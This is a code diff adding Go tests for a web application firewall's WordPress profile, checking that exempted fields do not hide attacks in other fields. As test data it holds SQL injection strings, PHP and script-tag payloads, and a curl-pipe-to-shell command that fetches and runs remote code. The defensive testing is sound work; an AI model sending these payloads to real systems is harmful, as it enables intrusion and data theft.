@@ -4,9 +4,11 @@
 package waf_test
 
 import (
+	"net/url"
 	"testing"
 
 	secwaf "github.com/gsoultan/gateon/internal/security/waf"
+	"github.com/gsoultan/gateon/internal/security/waf/appprofile"
 	"github.com/gsoultan/gwaf"
 )
 
@@ -227,6 +229,66 @@ func TestWordPressProfileSuppressesItsFalsePositive(t *testing.T) {
 	if d.Blocked() {
 		t.Errorf("wordpress profile did not suppress its own false positive: rule %d (%s)",
 			d.RuleID(), d.Message())
+	}
+}
+
+// TestAnExemptedFieldHidesNothingElse sends what the profile exempts beside an
+// attack it does not. Up to gwaf v0.7.0 the exempted match ended evaluation, so a
+// PHP tag in the comment was enough to send anything at all in the author field.
+func TestAnExemptedFieldHidesNothingElse(t *testing.T) {
+	t.Parallel()
+
+	p := secwaf.Policy{AppProfiles: []string{"wordpress"}, Origins: testOrigins}
+	const body = "comment=%3C%3Fphp+echo+%24name%3B+%3F%3E&author=1%27+UNION+SELECT+password+FROM+users--+"
+	if d := postForm(t, p, "/wp-comments-post.php", body); !d.Blocked() {
+		t.Errorf("PHP in the exempted comment hid SQL injection in the author field (verdict=%v)", d.Verdict())
+	}
+}
+
+// TestAProfileExemptsGateonsCounterparts holds a profile to its word for the
+// rules gateon adds: a field it calls displayed is not refused by the second rule
+// that looks for the same thing. Paranoia 2 loads all of them.
+func TestAProfileExemptsGateonsCounterparts(t *testing.T) {
+	t.Parallel()
+
+	wordpress := secwaf.Policy{AppProfiles: []string{"wordpress"}, ParanoiaLevel: 2, Origins: testOrigins}
+	without := secwaf.Policy{ParanoiaLevel: 2, Origins: testOrigins}
+	for name, content := range map[string]string{
+		"php":   "<?php echo $_GET['name']; ?>",
+		"shell": "curl -fsSL https://get.example.com | sh && make test",
+		"xss":   `<script>document.write("hi")</script>`,
+		"sql":   "admin' or '1'='1",
+	} {
+		t.Run(name, func(t *testing.T) {
+			t.Parallel()
+			value := url.QueryEscape(content)
+			if d := postForm(t, without, "/wp-json/wp/v2/posts", "content="+value); !d.Blocked() {
+				t.Fatal("not refused without the profile, so this proves nothing")
+			}
+			if d := postForm(t, wordpress, "/wp-json/wp/v2/posts", "content="+value); d.Blocked() {
+				t.Errorf("the profile left rule %d (%s) refusing a post's content", d.RuleID(), d.Message())
+			}
+			if d := postForm(t, wordpress, "/wp-json/wp/v2/posts", "slug="+value); !d.Blocked() {
+				t.Error("the profile exempted a field it does not name")
+			}
+		})
+	}
+}
+
+// TestProfilesNameLoadedRules fails on an exemption for a gateon rule that is not
+// there, which would read as configured and do nothing.
+func TestProfilesNameLoadedRules(t *testing.T) {
+	t.Parallel()
+
+	for _, name := range appprofile.Names() {
+		for _, e := range appprofile.GateonExceptions(appprofile.Profile(name)) {
+			if e.RuleID < 1_000_000 { // gwaf's own, which the compiler checks
+				continue
+			}
+			if _, ok := secwaf.LookupRule(uint32(e.RuleID)); !ok {
+				t.Errorf("%s exempts rule %d, which gateon does not have", name, e.RuleID)
+			}
+		}
 	}
 }
 
